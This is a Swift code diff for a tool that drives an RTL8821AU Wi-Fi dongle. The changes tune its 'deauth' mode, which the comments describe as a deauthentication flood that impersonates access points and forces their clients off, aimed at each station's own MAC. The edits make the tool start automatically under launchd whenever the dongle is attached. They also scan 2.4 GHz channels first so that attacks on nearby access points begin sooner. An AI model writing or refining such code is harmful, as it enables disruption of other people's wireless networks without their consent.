@@ -63,8 +63,16 @@ case "status": runStatusCommand(Array(args.dropFirst()))
 default: break
 }
 
+// launchd writes our stdout to a file: line-buffer it there instead of buffering for ever.
+setvbuf(stdout, nil, _IOLBF, 0)
+
 let chip: RTL8821AU
-do { chip = try RTL8821AU() } catch { fail("FAIL: \(error)") }
+do { chip = try RTL8821AU() } catch {
+    // For the deauth service a missing dongle is the normal idle state, not a crash: exit 0 so launchd
+    // does NOT sit in its throttle backoff, and the USB-attach event starts us instantly on plug-in.
+    if cmd == "deauth" { fputs("deauth: dongle not present, exiting until attach\n", stderr); exit(0) }
+    fail("FAIL: \(error)")
+}
 chip.log = { print("  [rtl] \($0)") }
 
 func firmware() -> [UInt8] {
@@ -444,8 +452,6 @@ case "scan":
     } catch { fail("FAIL: \(error)") }
 
 case "deauth":
-    // Run from launchd the output goes to a file, where Swift would buffer it for ever; flush per line instead.
-    setvbuf(stdout, nil, _IOLBF, 0)
     // Deauthentication flood: pretend to be an access point and tell its clients to leave.
     // Stations are learned from the traffic they send, because a deauth addressed to the broadcast address is
     // widely ignored; the frame that works is the one carrying the station's own MAC.
@@ -526,8 +532,9 @@ case "deauth":
     }
     if chans.isEmpty {
         let band = opt("--band") ?? conf.str("band") ?? "all"
-        if band == "5" || band == "all" { chans += RTL8821AU.channels5GHz }
+        // 2.4 GHz first: most nearby access points live there, so the first attacks land seconds earlier.
         if band == "2" || band == "all" { chans += RTL8821AU.channels2GHz }
+        if band == "5" || band == "all" { chans += RTL8821AU.channels5GHz }
     }
     let chansInRange = chans.filter { $0 >= 1 && $0 <= 165 }
     guard !chansInRange.isEmpty else { fail("no valid channel to work on") }
